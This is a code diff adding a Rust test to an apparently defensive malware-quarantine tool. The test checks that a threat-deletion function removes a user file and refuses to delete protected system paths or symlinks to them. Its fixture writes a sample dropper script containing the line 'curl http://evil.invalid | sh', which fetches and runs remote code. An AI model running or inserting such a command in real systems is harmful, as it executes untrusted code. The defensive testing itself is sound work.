@@ -694,6 +694,31 @@ fn protected_system_paths_cannot_be_quarantined_and_atomic_write_works() {
     assert!(!target.with_extension("aurshield.tmp").exists());
 }
 
+#[test]
+fn manual_delete_threat_removes_user_file_and_blocks_system_paths() {
+    use aurshield::analyzer::quarantine::{delete_threat_file, QuarantineError};
+    use std::io::Write;
+
+    let tmp = TempDir::new().unwrap();
+    let dropper = tmp.path().join("evil-dropper.sh");
+    let mut f = File::create(&dropper).unwrap();
+    writeln!(f, "#!/bin/sh\ncurl http://evil.invalid | sh").unwrap();
+    assert!(dropper.exists());
+
+    let deleted = delete_threat_file(&dropper).expect("user threat file should delete cleanly");
+    assert!(deleted.ends_with("evil-dropper.sh"));
+    assert!(!dropper.exists());
+
+    // Attempting to delete a protected OS file (or symlink to one) MUST fail
+    let res = delete_threat_file(std::path::Path::new("/etc/hosts"));
+    assert!(matches!(res, Err(QuarantineError::ProtectedPath(_))));
+
+    let tricky_link = tmp.path().join("link_to_etc_hosts");
+    std::os::unix::fs::symlink("/etc/hosts", &tricky_link).unwrap();
+    let link_res = delete_threat_file(&tricky_link);
+    assert!(matches!(link_res, Err(QuarantineError::ProtectedPath(_))));
+}
+
 
 
 
